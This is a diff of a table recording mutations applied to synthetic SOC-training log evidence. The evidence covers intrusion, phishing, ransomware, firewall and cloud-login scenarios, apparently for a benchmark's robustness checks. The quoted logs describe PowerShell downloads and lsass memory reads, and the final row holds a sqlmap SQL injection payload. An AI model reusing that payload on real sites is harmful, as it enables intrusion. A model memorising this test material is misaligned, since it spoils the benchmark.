-| intel-feed | ip | `intel-feed@5/2/1` | B:6: 2025-01-16T11:40:50Z proxy01 client=WS-MKT-058 CONNECT 203.0.113.189:443 status=200 => 2025-01-16T11:40:50Z proxy01 client=WS-MKT-058 CONNECT 203.0.113.228:443 status=200 |
-| intel-feed | ip | `intel-feed@5/2/2` | B:6: 2025-02-17T10:30:31Z proxy01 client=WS-ENG-127 CONNECT 203.0.113.189:443 status=200 => 2025-02-17T10:30:31Z proxy01 client=WS-ENG-127 CONNECT 203.0.113.228:443 status=200 |
-| intel-feed | name | `intel-feed@5/5/3` | B:6: Jun  4 15:04:49 dns01 query cdn-hub.invalid A from client=WS-HR-109 => Jun  4 15:04:49 dns01 query cdn-hub.invalidx A from client=WS-HR-109 |
-| intel-feed | line | `intel-feed@5/8/1` | B:6 replaced by a copy of B:7 |
-| intel-feed | evidence | `intel-feed@5/1/2` | task block: evidence A:6 moved to A:1 |
-| intel-feed | evidence | `intel-feed@5/2/1` | task host: evidence B:6 moved to B:2 |
+| vuln-cred | name | `vuln-cred@6/1/1` | A:3: web01.corp.example   25/tcp   Exim outdated     220 ESMTP Exim 4.95 Ubuntu => web01.corp.examplex   25/tcp   Exim outdated     220 ESMTP Exim 4.95 Ubuntu |
+| vuln-cred | name | `vuln-cred@6/1/2` | A:3: web01.corp.example   25/tcp   Exim outdated     220 ESMTP Exim 4.95 Ubuntu => web01.corp.examplex   25/tcp   Exim outdated     220 ESMTP Exim 4.95 Ubuntu |
+| vuln-cred | line | `vuln-cred@6/1/2` | A:3 replaced by a copy of A:4 |
+| vuln-cred | line | `vuln-cred@6/2/1` | A:4 replaced by a copy of A:3 |
+| vuln-cred | evidence | `vuln-cred@6/1/2` | task falsepos: evidence B:3 moved to B:8 |
+| vuln-cred | evidence | `vuln-cred@6/2/3` | task localonly: evidence B:9 moved to B:5 |
+| vuln-controls | line | `vuln-controls@2/1/3` | C:3 replaced by a copy of C:4 |
+| vuln-controls | line | `vuln-controls@2/8/1` | C:3 replaced by a copy of C:4 |
+| vuln-controls | evidence | `vuln-controls@2/2/2` | task interim: evidence C:2 moved to C:4 |
+| vuln-controls | evidence | `vuln-controls@2/4/1` | task interimfn: evidence C:3 moved to C:4 |
+| intel-attack | name | `intel-attack@6/1/1` | A:3: 2025-04-21 16:32  Word launched hidden PowerShell that downloaded a script from files-share.example => 2025-04-21 16:32  Word launched hidden PowerShell that downloaded a script from files-share. |
+| intel-attack | name | `intel-attack@6/1/2` | A:6: 2025-04-21 18:19  An unsigned process read the memory of lsass.exe on the workstation => 2025-04-21 18:19  An unsigned process read the memory of lsass.exex on the workstation |
+| intel-attack | line | `intel-attack@6/2/3` | A:5 replaced by a copy of A:7 |
+| intel-attack | line | `intel-attack@6/4/3` | A:3 replaced by a copy of A:7 |
+| intel-attack | evidence | `intel-attack@6/1/2` | task tactic: evidence A:6 moved to A:4 |
+| intel-attack | evidence | `intel-attack@6/1/3` | task ioc: evidence B:6 moved to B:5 |
+| intel-feed | ip | `intel-feed@6/1/2` | B:10: 2025-10-01T13:45:10Z proxy01 client=WS-FIN-039 CONNECT 203.0.113.237:443 status=200 => 2025-10-01T13:45:10Z proxy01 client=WS-FIN-039 CONNECT 203.0.113.26:443 status=200 |
+| intel-feed | ip | `intel-feed@6/4/3` | B:14: 2025-05-22T17:25:11Z proxy01 client=WS-MKT-025 CONNECT 203.0.113.164:443 status=200 => 2025-05-22T17:25:11Z proxy01 client=WS-MKT-025 CONNECT 203.0.113.203:443 status=200 |
+| intel-feed | evidence | `intel-feed@6/2/1` | task host: evidence B:6 moved to B:2 |
+| intel-feed | evidence | `intel-feed@6/4/1` | task host: evidence B:9 moved to B:4 |
 | intel-actor | timestamp | `intel-actor@5/1/2` | B:6: 2025-09-16T14:48:13Z  HQ      amara.nguyen    Sales manager           Stopped the DLP agent service on their laptop                      - => 2025-09-16T17:48:13Z  HQ      amara.nguyen    Sales m |
 | intel-actor | timestamp | `intel-actor@5/2/1` | B:3: 2025-02-09T22:29:25Z  HQ      wen.petrov      Design engineer      Downloaded 12 GB of design files; resignation submitted last week  - => 2025-02-09T04:29:25Z  HQ      wen.petrov      Design eng |
 | intel-actor | name | `intel-actor@5/1/1` | B:5: 2025-09-16T14:48:13Z  HQ      amara.nguyen    Sales manager         Stopped the DLP agent service on their laptop          - => 2025-09-16T14:48:13Z  HQ      amara.nguyenx    Sales manager        |
@@ -186,46 +178,46 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | ir-p0 | name | `ir-p0@6/1/2` | A:8: 2025-04-10T08:45:23Z  WS-FIN-122  Beacon to pay-relay.test every 60 s started => 2025-04-10T08:45:23Z  WS-FIN-129  Beacon to pay-relay.test every 60 s started |
 | ir-p0 | line | `ir-p0@6/1/3` | A:10 replaced by a copy of A:6 |
 | ir-p0 | line | `ir-p0@6/2/2` | B:6 replaced by a copy of B:5 |
-| ir-p0 | evidence | `ir-p0@6/1/1` | task contain: evidence A:9 moved to A:1 |
 | ir-p0 | evidence | `ir-p0@6/1/2` | task p0: evidence A:11 moved to A:4 |
-| ir-cloud | ip | `ir-cloud@6/2/1` | A:9: 2025-04-03T09:26:57Z  hiro.olsen      198.51.100.192  Singapore, SG  Web mail      MFA denied => 2025-04-03T09:26:57Z  hiro.olsen      198.51.100.231  Singapore, SG  Web mail      MFA denied |
-| ir-cloud | ip | `ir-cloud@6/2/2` | A:11: 2025-04-03T09:27:21Z  hiro.olsen      198.51.100.192  Singapore, SG  Web mail      MFA denied => 2025-04-03T09:27:21Z  hiro.olsen      198.51.100.231  Singapore, SG  Web mail      MFA denied |
-| ir-cloud | name | `ir-cloud@6/1/1` | A:11: 2025-09-16T10:34:20Z  jonas.keller    198.51.100.105  Sao Paulo, BR  Web mail      MFA denied => 2025-09-16T10:34:20Z  jonas.kellerx    198.51.100.105  Sao Paulo, BR  Web mail      MFA denied |
-| ir-cloud | name | `ir-cloud@6/2/1` | A:11: 2025-04-03T09:27:57Z  hiro.olsen      198.51.100.192  Singapore, SG  Web mail      MFA denied => 2025-04-03T09:27:57Z  hiro.olsenx      198.51.100.192  Singapore, SG  Web mail      MFA denied |
-| ir-cloud | evidence | `ir-cloud@6/1/2` | task account: evidence A:16 moved to A:11 |
-| ir-cloud | evidence | `ir-cloud@6/1/3` | task order: evidence B:8 moved to B:3 |
-| ir-cloud | fact | `ir-cloud@6/9/2` | task eradicate explanation p-mfa: Correct: made from the attacker’s address 203.0.113.67; it lets the attacker pas => Correct: made from the attacker’s address 203.0.113.190; it lets the attacker pa |
+| ir-p0 | evidence | `ir-p0@6/3/1` | task contain: evidence A:7 moved to A:3 |
+| ir-cloud | ip | `ir-cloud@7/2/1` | A:9: 2025-04-03T09:26:57Z  hiro.olsen      198.51.100.192  Singapore, SG  Web mail      MFA denied => 2025-04-03T09:26:57Z  hiro.olsen      198.51.100.231  Singapore, SG  Web mail      MFA denied |
+| ir-cloud | ip | `ir-cloud@7/2/2` | A:11: 2025-04-03T09:27:21Z  hiro.olsen      198.51.100.192  Singapore, SG  Web mail      MFA denied => 2025-04-03T09:27:21Z  hiro.olsen      198.51.100.231  Singapore, SG  Web mail      MFA denied |
+| ir-cloud | name | `ir-cloud@7/1/1` | A:11: 2025-09-16T10:34:20Z  jonas.keller    198.51.100.105  Sao Paulo, BR  Web mail      MFA denied => 2025-09-16T10:34:20Z  jonas.kellerx    198.51.100.105  Sao Paulo, BR  Web mail      MFA denied |
+| ir-cloud | name | `ir-cloud@7/2/1` | A:11: 2025-04-03T09:27:57Z  hiro.olsen      198.51.100.192  Singapore, SG  Web mail      MFA denied => 2025-04-03T09:27:57Z  hiro.olsenx      198.51.100.192  Singapore, SG  Web mail      MFA denied |
+| ir-cloud | evidence | `ir-cloud@7/1/2` | task account: evidence A:16 moved to A:11 |
+| ir-cloud | evidence | `ir-cloud@7/1/3` | task order: evidence B:8 moved to B:3 |
+| ir-cloud | fact | `ir-cloud@7/9/2` | task eradicate explanation p-mfa: Correct: made from the attacker’s address 203.0.113.67; it lets the attacker pas => Correct: made from the attacker’s address 203.0.113.190; it lets the attacker pa |
 | ir-metrics | timestamp | `ir-metrics@5/1/2` | A:3: INC-2403  High      Resolved                2025-12-18T16:42:00Z      2025-12-18T17:29:00Z  2025-12-19T00:01:00Z  2025-12-20T20:14:00Z => INC-2403  High      Resolved                2025-12-18T21 |
 | ir-metrics | timestamp | `ir-metrics@5/1/3` | A:4: INC-2405  Critical  Resolved                2025-12-20T16:37:00Z      2025-12-20T21:27:00-05:00  2025-12-20T23:13:00-05:00  2025-12-22T09:06:00-05:00 => INC-2405  Critical  Resolved               |
 | ir-metrics | line | `ir-metrics@5/1/1` | B:2 replaced by a copy of B:5 |
 | ir-metrics | line | `ir-metrics@5/3/2` | B:3 replaced by a copy of B:5 |
 | ir-metrics | evidence | `ir-metrics@5/1/1` | task mttc: evidence A:6 moved to A:5 |
 | ir-metrics | evidence | `ir-metrics@5/1/2` | task ttd: evidence B:2 moved to B:1 |
-| fw-rules | ip | `fw-rules@3/1/1` | C:3: 2025-05-05T13:42:32Z fw-core DENY TCP 10.153.10.23:40131 -> 10.153.30.38:1433 => 2025-05-05T13:42:32Z fw-core DENY TCP 10.153.10.62:40131 -> 10.153.30.38:1433 |
-| fw-rules | ip | `fw-rules@3/1/3` | C:7: 2025-05-05T13:44:04Z fw-edge ALLOW TCP 10.153.60.168:40524 -> 203.0.113.3:443 => 2025-05-05T13:44:04Z fw-edge ALLOW TCP 10.153.60.207:40524 -> 203.0.113.3:443 |
-| fw-rules | timestamp | `fw-rules@3/7/3` | C:18: 2025-04-03T10:12:37Z fw-edge ALLOW TCP 10.215.30.170:40524 -> 198.51.100.87:443 => 2025-04-03T15:12:37Z fw-edge ALLOW TCP 10.215.30.170:40524 -> 198.51.100.87:443 |
-| fw-rules | rule | `fw-rules@3/2/1` | A:7: 40  ALLOW   10.154.50.0/24  10.154.70.0/24  443      TCP    Staff to intranet web => 40  DENY   10.154.50.0/24  10.154.70.0/24  443      TCP    Staff to intranet web |
-| fw-rules | rule | `fw-rules@3/2/2` | A:7: 40  ALLOW   10.154.50.0/24  10.154.70.0/24  443      TCP    Staff to intranet web => 40  DENY   10.154.50.0/24  10.154.70.0/24  443      TCP    Staff to intranet web |
-| fw-rules | line | `fw-rules@3/8/1` | C:4 replaced by a copy of C:5 |
-| fw-rules | line | `fw-rules@3/8/3` | C:11 replaced by a copy of C:12 |
-| fw-rules | evidence | `fw-rules@3/1/1` | task fix: evidence A:5 moved to A:1 |
-| fw-rules | evidence | `fw-rules@3/2/1` | task fix: evidence A:5 moved to A:2 |
-| fw-egress | ip | `fw-egress@4/1/1` | B:5: 2025-05-05T15:22:26Z  fw-hq  10.10.20.99   198.51.100.233  25     TCP    5821    40 => 2025-05-05T15:22:26Z  fw-hq  10.10.20.138   198.51.100.233  25     TCP    5821    40 |
-| fw-egress | ip | `fw-egress@4/1/2` | B:6: 2025-05-05T15:22:26Z  fw-hq  10.10.20.99   198.51.100.233  25     TCP    5821    40 => 2025-05-05T15:22:26Z  fw-hq  10.10.20.138   198.51.100.233  25     TCP    5821    40 |
-| fw-egress | timestamp | `fw-egress@4/2/1` | B:13: 2025-04-15T13:19:58Z  fw-hq  10.60.5.53   198.51.100.19  25     TCP    2609    40 => 2025-04-15T20:19:58Z  fw-hq  10.60.5.53   198.51.100.19  25     TCP    2609    40 |
-| fw-egress | timestamp | `fw-egress@4/2/3` | B:28: 2025-04-15T13:19:58Z       fw-hq  10.60.5.53   198.51.100.19   25     TCP    2609        40 => 2025-04-15T20:19:58Z       fw-hq  10.60.5.53   198.51.100.19   25     TCP    2609        40 |
-| fw-egress | line | `fw-egress@4/6/1` | B:5 replaced by a copy of B:6 |
-| fw-egress | line | `fw-egress@4/10/3` | B:7 replaced by a copy of B:6 |
-| fw-egress | evidence | `fw-egress@4/1/1` | task culprit: evidence B:11 moved to B:1 |
-| fw-egress | evidence | `fw-egress@4/1/2` | task violations: evidence B:15 moved to B:16 |
-| fw-segment | ip | `fw-segment@4/1/2` | C:8: 2025-02-27T16:14:38Z  10.41.74.172     10.41.71.229   TCP 3389  17 => 2025-02-27T16:14:38Z  10.41.74.211     10.41.71.229   TCP 3389  17 |
-| fw-segment | ip | `fw-segment@4/1/3` | C:6: 2025-02-26T14:47:14Z       10.41.41.6       172.16.95.136   UDP 161   215 => 2025-02-26T14:47:14Z       10.41.41.45       172.16.95.136   UDP 161   215 |
-| fw-segment | timestamp | `fw-segment@4/1/1` | C:6: 2025-03-02T02:46:58Z  192.0.2.29       10.41.71.229  TCP 8443  15 => 2025-03-02T09:46:58Z  192.0.2.29       10.41.71.229  TCP 8443  15 |
-| fw-segment | timestamp | `fw-segment@4/1/3` | C:7: 2025-02-27T16:14:38Z       10.41.74.172     10.41.71.229    TCP 3389  17 => 2025-02-27T00:14:38Z       10.41.74.172     10.41.71.229    TCP 3389  17 |
-| fw-segment | line | `fw-segment@4/1/1` | C:4 replaced by a copy of C:5 |
-| fw-segment | line | `fw-segment@4/2/2` | A:4 replaced by a copy of A:8 |
-| fw-segment | evidence | `fw-segment@4/1/1` | task flows: evidence B:10 moved to B:1 |
-| fw-segment | evidence | `fw-segment@4/1/3` | task eastwest: evidence A:4 moved to A:5 |
+| fw-rules | ip | `fw-rules@4/1/1` | C:3: 2025-05-05T13:42:32Z fw-core DENY TCP 10.153.10.23:40131 -> 10.153.30.38:1433 => 2025-05-05T13:42:32Z fw-core DENY TCP 10.153.10.62:40131 -> 10.153.30.38:1433 |
+| fw-rules | ip | `fw-rules@4/1/3` | C:7: 2025-05-05T13:44:04Z fw-edge ALLOW TCP 10.153.60.168:40524 -> 203.0.113.3:443 => 2025-05-05T13:44:04Z fw-edge ALLOW TCP 10.153.60.207:40524 -> 203.0.113.3:443 |
+| fw-rules | timestamp | `fw-rules@4/7/3` | C:18: 2025-04-03T10:12:37Z fw-edge ALLOW TCP 10.215.30.170:40524 -> 198.51.100.87:443 => 2025-04-03T15:12:37Z fw-edge ALLOW TCP 10.215.30.170:40524 -> 198.51.100.87:443 |
+| fw-rules | rule | `fw-rules@4/2/1` | A:7: 40  ALLOW   10.154.50.0/24  10.154.70.0/24  443      TCP    Staff to intranet web => 40  DENY   10.154.50.0/24  10.154.70.0/24  443      TCP    Staff to intranet web |
+| fw-rules | rule | `fw-rules@4/2/2` | A:7: 40  ALLOW   10.154.50.0/24  10.154.70.0/24  443      TCP    Staff to intranet web => 40  DENY   10.154.50.0/24  10.154.70.0/24  443      TCP    Staff to intranet web |
+| fw-rules | line | `fw-rules@4/8/1` | C:4 replaced by a copy of C:5 |
+| fw-rules | line | `fw-rules@4/8/3` | C:11 replaced by a copy of C:12 |
+| fw-rules | evidence | `fw-rules@4/2/1` | task fix: evidence A:5 moved to A:2 |
+| fw-rules | evidence | `fw-rules@4/2/2` | task contain: evidence C:12 moved to C:1 |
+| fw-egress | ip | `fw-egress@5/1/1` | B:5: 2025-05-05T15:22:26Z  fw-hq  10.10.20.99   198.51.100.233  25     TCP    5821    40 => 2025-05-05T15:22:26Z  fw-hq  10.10.20.138   198.51.100.233  25     TCP    5821    40 |
+| fw-egress | ip | `fw-egress@5/1/2` | B:6: 2025-05-05T15:22:26Z  fw-hq  10.10.20.99   198.51.100.233  25     TCP    5821    40 => 2025-05-05T15:22:26Z  fw-hq  10.10.20.138   198.51.100.233  25     TCP    5821    40 |
+| fw-egress | timestamp | `fw-egress@5/2/1` | B:13: 2025-04-15T13:19:58Z  fw-hq  10.60.5.53   198.51.100.19  25     TCP    2609    40 => 2025-04-15T20:19:58Z  fw-hq  10.60.5.53   198.51.100.19  25     TCP    2609    40 |
+| fw-egress | timestamp | `fw-egress@5/2/3` | B:28: 2025-04-15T13:19:58Z       fw-hq  10.60.5.53   198.51.100.19   25     TCP    2609        40 => 2025-04-15T20:19:58Z       fw-hq  10.60.5.53   198.51.100.19   25     TCP    2609        40 |
+| fw-egress | line | `fw-egress@5/6/1` | B:5 replaced by a copy of B:6 |
+| fw-egress | line | `fw-egress@5/10/3` | B:7 replaced by a copy of B:6 |
+| fw-egress | evidence | `fw-egress@5/1/2` | task violations: evidence B:15 moved to B:16 |
+| fw-egress | evidence | `fw-egress@5/1/3` | task dns: evidence C:4 moved to C:3 |
+| fw-segment | ip | `fw-segment@5/1/2` | C:8: 2025-02-27T16:14:38Z  10.41.74.172     10.41.71.229   TCP 3389  17 => 2025-02-27T16:14:38Z  10.41.74.211     10.41.71.229   TCP 3389  17 |
+| fw-segment | ip | `fw-segment@5/1/3` | C:6: 2025-02-26T14:47:14Z       10.41.41.6       172.16.95.136   UDP 161   215 => 2025-02-26T14:47:14Z       10.41.41.45       172.16.95.136   UDP 161   215 |
+| fw-segment | timestamp | `fw-segment@5/1/1` | C:6: 2025-03-02T02:46:58Z  192.0.2.29       10.41.71.229  TCP 8443  15 => 2025-03-02T09:46:58Z  192.0.2.29       10.41.71.229  TCP 8443  15 |
+| fw-segment | timestamp | `fw-segment@5/1/3` | C:7: 2025-02-27T16:14:38Z       10.41.74.172     10.41.71.229    TCP 3389  17 => 2025-02-27T00:14:38Z       10.41.74.172     10.41.71.229    TCP 3389  17 |
+| fw-segment | line | `fw-segment@5/1/1` | C:4 replaced by a copy of C:5 |
+| fw-segment | line | `fw-segment@5/2/2` | A:4 replaced by a copy of A:8 |
+| fw-segment | evidence | `fw-segment@5/1/3` | task eastwest: evidence A:4 moved to A:5 |
+| fw-segment | evidence | `fw-segment@5/2/1` | task flows: evidence B:4 moved to B:2 |
 | malware-sandbox | ip | `malware-sandbox@4/1/3` | B:8: 2025-12-22 11:10:04 client 172.20.4.171 (WS-HR-171) query A pay-share.invalid => 2025-12-22 11:10:04 client 172.20.4.210 (WS-HR-171) query A pay-share.invalid |
 | malware-sandbox | ip | `malware-sandbox@4/2/2` | B:3: 2025-11-26 11:29:03 client 172.20.4.99 (WS-FIN-099) query A share-check.test => 2025-11-26 11:29:03 client 172.20.4.138 (WS-FIN-099) query A share-check.test |
 | malware-sandbox | name | `malware-sandbox@4/1/2` | A:8: Created C:\Users\Public\syncagent.exe (SHA256 6c031b7c68ca9049a7889fdf326a15c9ed4894d1017c9937736719eeadcdfe25) => Created C:\Users\Public\syncagent.exex (SHA256 6c031b7c68ca9049a7889fdf326a15c9e |
@@ -234,40 +226,40 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | malware-sandbox | line | `malware-sandbox@4/5/3` | A:8 replaced by a copy of A:19 |
 | malware-sandbox | evidence | `malware-sandbox@4/1/1` | task ioc: evidence A:12 moved to A:1 |
 | malware-sandbox | evidence | `malware-sandbox@4/1/2` | task type: evidence A:17 moved to A:18 |
-| mal-ransom | ip | `mal-ransom@4/1/1` | A:11: 2025-09-01T11:07:50Z  172.20.4.139  tariq.nguyen  CREATE  \\FS01\Projects\HOW_TO_RESTORE.txt => 2025-09-01T11:07:50Z  172.20.4.217  tariq.nguyen  CREATE  \\FS01\Projects\HOW_TO_RESTORE.txt |
-| mal-ransom | ip | `mal-ransom@4/1/3` | A:10: 2025-09-01T11:05:20Z  172.20.4.5    svc_archive      RENAME  \\FS01\Legal\old\plan_b.docx -> \Archive\2023\plan_b.docx.bak => 2025-09-01T11:05:20Z  172.20.4.44    svc_archive      RENAME  \\FS01 |
-| mal-ransom | name | `mal-ransom@4/2/1` | A:5: 2025-08-05T12:47:32Z  172.20.4.99   amara.tanaka  RENAME  \\FS01\Projects\Alpha\tender.pdf -> \Projects\Archive-Alpha\tender.pdf => 2025-08-05T12:47:32Z  172.20.4.99   amara.tanakax  RENAME  \\FS |
-| mal-ransom | name | `mal-ransom@4/6/3` | A:18: 2025-02-11T13:29:57Z  172.20.4.96   rosa.okafor    RENAME  \\FS01\Projects\Alpha\budget_2025.xlsx -> \Projects\Archive-Alpha\budget_2025.xlsx => 2025-02-11T13:29:57Z  172.20.4.96   rosa.okaforx  |
-| mal-ransom | line | `mal-ransom@4/2/1` | B:3 replaced by a copy of B:4 |
-| mal-ransom | evidence | `mal-ransom@4/1/2` | task source: evidence A:19 moved to A:10 |
-| mal-ransom | evidence | `mal-ransom@4/2/1` | task account: evidence B:3 moved to B:5 |
-| mal-static | line | `mal-static@4/2/3` | B:5 replaced by a copy of B:15 |
-| mal-static | line | `mal-static@4/4/2` | B:3 replaced by a copy of B:8 |
-| mal-static | evidence | `mal-static@4/1/2` | task disguised: evidence A:4 moved to A:6 |
-| mal-static | evidence | `mal-static@4/2/2` | task iocs: evidence B:13 moved to B:9 |
-| phish-headers | ip | `phish-headers@7/1/1` | C:1: 2025-03-03 14:17:00 172.18.22.212 rosa.ibrahim GET https://share-center.invalid/reset?u=rosa.ibrahim 200 4526 "Mozilla/5.0" => 2025-03-03 14:17:00 172.18.22.251 rosa.ibrahim GET https://share-cen |
-| phish-headers | ip | `phish-headers@7/1/3` | A:6: Authentication-Results: mx03.meridianretail.example; spf=fail (sender IP is 203.0.113.203) smtp.mailfrom=meridianretail.example; dkim=none (message not signed); dmarc=fail (p=quarantine) header.f |
-| phish-headers | timestamp | `phish-headers@7/10/1` | C:9: 2025-01-06 16:37:50 172.20.4.122 quinn.novak POST https://data-update.example/reset/submit 302 570 "Mozilla/5.0" => 2025-01-06 20:37:50 172.20.4.122 quinn.novak POST https://data-update.example/r |
-| phish-headers | status | `phish-headers@7/1/1` | C:1: 2025-03-03 14:17:00 172.18.22.212 rosa.ibrahim GET https://share-center.invalid/reset?u=rosa.ibrahim 200 4526 "Mozilla/5.0" => 2025-03-03 14:17:00 172.18.22.212 rosa.ibrahim GET https://share-cen |
-| phish-headers | status | `phish-headers@7/1/2` | C:5: 2025-11-04 10:44:11 172.18.22.73 jonas.moreau GET https://share-center.invalid/reset?u=jonas.moreau 200 4112 "Mozilla/5.0" => 2025-11-04 10:44:11 172.18.22.73 jonas.moreau GET https://share-cente |
-| phish-headers | name | `phish-headers@7/1/2` | C:2: 2025-11-04 10:29:10 172.18.22.254 - GET https://share-center.invalid/reset?u=uma.moreau 200 4954 "url-scanner/2.1" => 2025-11-04 10:29:10 172.18.22.254 - GET https://share-center.invalid/reset?u= |
-| phish-headers | name | `phish-headers@7/1/3` | B:9: ben.rahman@meridianretail.example    Quarantined         <d899785f2028d709@mail.update-store.test> => ben.rahman@meridianretail.examplex    Quarantined         <d899785f2028d709@mail.update-store |
-| phish-headers | line | `phish-headers@7/3/2` | B:3 replaced by a copy of B:6 |
-| phish-headers | line | `phish-headers@7/3/3` | B:6 replaced by a copy of B:7 |
-| phish-headers | evidence | `phish-headers@7/1/1` | task dmarc: evidence A:6 moved to A:1 |
-| phish-headers | evidence | `phish-headers@7/1/3` | task classify: evidence B:7 moved to B:6 |
+| mal-ransom | ip | `mal-ransom@5/1/1` | A:11: 2025-09-01T11:07:50Z  172.20.4.139  tariq.nguyen  CREATE  \\FS01\Projects\HOW_TO_RESTORE.txt => 2025-09-01T11:07:50Z  172.20.4.217  tariq.nguyen  CREATE  \\FS01\Projects\HOW_TO_RESTORE.txt |
+| mal-ransom | ip | `mal-ransom@5/1/3` | A:10: 2025-09-01T11:05:20Z  172.20.4.5    svc_archive      RENAME  \\FS01\Legal\old\plan_b.docx -> \Archive\2023\plan_b.docx.bak => 2025-09-01T11:05:20Z  172.20.4.44    svc_archive      RENAME  \\FS01 |
+| mal-ransom | name | `mal-ransom@5/2/1` | A:5: 2025-08-05T12:47:32Z  172.20.4.99   amara.tanaka  RENAME  \\FS01\Projects\Alpha\tender.pdf -> \Projects\Archive-Alpha\tender.pdf => 2025-08-05T12:47:32Z  172.20.4.99   amara.tanakax  RENAME  \\FS |
+| mal-ransom | name | `mal-ransom@5/6/3` | A:18: 2025-02-11T13:29:57Z  172.20.4.96   rosa.okafor    RENAME  \\FS01\Projects\Alpha\budget_2025.xlsx -> \Projects\Archive-Alpha\budget_2025.xlsx => 2025-02-11T13:29:57Z  172.20.4.96   rosa.okaforx  |
+| mal-ransom | line | `mal-ransom@5/2/1` | B:3 replaced by a copy of B:4 |
+| mal-ransom | evidence | `mal-ransom@5/1/2` | task source: evidence A:19 moved to A:10 |
+| mal-ransom | evidence | `mal-ransom@5/2/1` | task account: evidence B:3 moved to B:5 |
+| mal-static | line | `mal-static@5/2/3` | B:5 replaced by a copy of B:15 |
+| mal-static | line | `mal-static@5/4/2` | B:3 replaced by a copy of B:8 |
+| mal-static | evidence | `mal-static@5/1/2` | task disguised: evidence A:4 moved to A:6 |
+| mal-static | evidence | `mal-static@5/2/2` | task iocs: evidence B:13 moved to B:9 |
+| phish-headers | ip | `phish-headers@8/1/1` | C:1: 2025-03-03 14:17:00 172.18.22.212 rosa.ibrahim GET https://share-center.invalid/reset?u=rosa.ibrahim 200 4526 "Mozilla/5.0" => 2025-03-03 14:17:00 172.18.22.251 rosa.ibrahim GET https://share-cen |
+| phish-headers | ip | `phish-headers@8/1/3` | A:6: Authentication-Results: mx03.meridianretail.example; spf=fail (sender IP is 203.0.113.203) smtp.mailfrom=meridianretail.example; dkim=none (message not signed); dmarc=fail (p=quarantine) header.f |
+| phish-headers | timestamp | `phish-headers@8/10/1` | C:9: 2025-01-06 16:37:50 172.20.4.122 quinn.novak POST https://data-update.example/reset/submit 302 570 "Mozilla/5.0" => 2025-01-06 20:37:50 172.20.4.122 quinn.novak POST https://data-update.example/r |
+| phish-headers | status | `phish-headers@8/1/1` | C:1: 2025-03-03 14:17:00 172.18.22.212 rosa.ibrahim GET https://share-center.invalid/reset?u=rosa.ibrahim 200 4526 "Mozilla/5.0" => 2025-03-03 14:17:00 172.18.22.212 rosa.ibrahim GET https://share-cen |
+| phish-headers | status | `phish-headers@8/1/2` | C:5: 2025-11-04 10:44:11 172.18.22.73 jonas.moreau GET https://share-center.invalid/reset?u=jonas.moreau 200 4112 "Mozilla/5.0" => 2025-11-04 10:44:11 172.18.22.73 jonas.moreau GET https://share-cente |
+| phish-headers | name | `phish-headers@8/1/2` | C:2: 2025-11-04 10:29:10 172.18.22.254 - GET https://share-center.invalid/reset?u=uma.moreau 200 4954 "url-scanner/2.1" => 2025-11-04 10:29:10 172.18.22.254 - GET https://share-center.invalid/reset?u= |
+| phish-headers | name | `phish-headers@8/1/3` | B:9: ben.rahman@meridianretail.example    Quarantined         <d899785f2028d709@mail.update-store.test> => ben.rahman@meridianretail.examplex    Quarantined         <d899785f2028d709@mail.update-store |
+| phish-headers | line | `phish-headers@8/3/2` | B:3 replaced by a copy of B:6 |
+| phish-headers | line | `phish-headers@8/3/3` | B:6 replaced by a copy of B:7 |
+| phish-headers | evidence | `phish-headers@8/1/1` | task dmarc: evidence A:6 moved to A:1 |
+| phish-headers | evidence | `phish-headers@8/1/3` | task classify: evidence B:7 moved to B:6 |
 | phish-attach | timestamp | `phish-attach@5/1/2` | A:8: 2025-11-19T16:45:23Z  finance.ops@meridianretail.example  wen.castillo@meridianretail.example  You have a secure message  Secure_Message.xlsm => 2025-11-19T21:45:23Z  finance.ops@meridianretail.e |
 | phish-attach | timestamp | `phish-attach@5/2/3` | A:10: 2025-07-22T19:41:30Z       claims@login-center.example         zoe.brennan@meridianretail.example   Payment details                   Payment_Details.zip => 2025-07-22T23:41:30Z       claims@log |
 | phish-attach | name | `phish-attach@5/1/1` | B:6: Statement_Q3.docm    DOCM, unsigned VBA macro with AutoOpen launching powershell.exe => Statement_Q3.docm    DOCM, unsigned VBA macro with AutoOpen launching powershell.exex |
 | phish-attach | name | `phish-attach@5/1/2` | C:4: claims@portal-host.test             Encrypted claims archives; the password is agreed by phone, never sent by email => claims@portal-host.testx             Encrypted claims archives; the password |
 | phish-attach | line | `phish-attach@5/2/1` | C:4 replaced by a copy of C:3 |
 | phish-attach | line | `phish-attach@5/5/2` | C:4 replaced by a copy of C:5 |
-| phish-attach | evidence | `phish-attach@5/1/1` | task technique: evidence B:6 moved to B:1 |
 | phish-attach | evidence | `phish-attach@5/1/2` | task malicious: evidence B:8 moved to B:7 |
-| phish-url | name | `phish-url@5/3/3` | A:5: L-3   (company logo image)                        https://northwind-health.cdnvendor.test/assets/logo.png => L-3   (company logo image)                        https://northwind-health.cdnvendor.t |
-| phish-url | name | `phish-url@5/4/2` | A:4: L-2   (company logo image)                       https://larkspur-county.cdnvendor.test/assets/logo.png => L-2   (company logo image)                       https://larkspur-county.cdnvendor.test/ |
-| phish-url | evidence | `phish-url@5/4/1` | task handle: evidence A:6 moved to A:5 |
-| phish-url | evidence | `phish-url@5/6/3` | task benign: evidence A:8 moved to A:1 |
+| phish-attach | evidence | `phish-attach@5/1/3` | task control: evidence B:9 moved to B:2 |
+| phish-url | name | `phish-url@6/3/3` | A:5: L-3   (company logo image)                        https://northwind-health.cdnvendor.test/assets/logo.png => L-3   (company logo image)                        https://northwind-health.cdnvendor.t |
+| phish-url | name | `phish-url@6/4/2` | A:4: L-2   (company logo image)                       https://larkspur-county.cdnvendor.test/assets/logo.png => L-2   (company logo image)                       https://larkspur-county.cdnvendor.test/ |
+| phish-url | evidence | `phish-url@6/4/1` | task handle: evidence A:6 moved to A:5 |
+| phish-url | evidence | `phish-url@6/9/1` | task handle: evidence A:3 moved to A:4 |
 | web-attacks | ip | `web-attacks@4/1/1` | A:5: 192.0.2.183 - - [19/Feb/2025:15:33:14 +0000] "GET /products.php?id=7%27%20OR%20%271%27=%271 HTTP/1.1" 403 199 "-" "sqlmap/1.7.2" => 192.0.2.222 - - [19/Feb/2025:15:33:14 +0000] "GET /products.php |
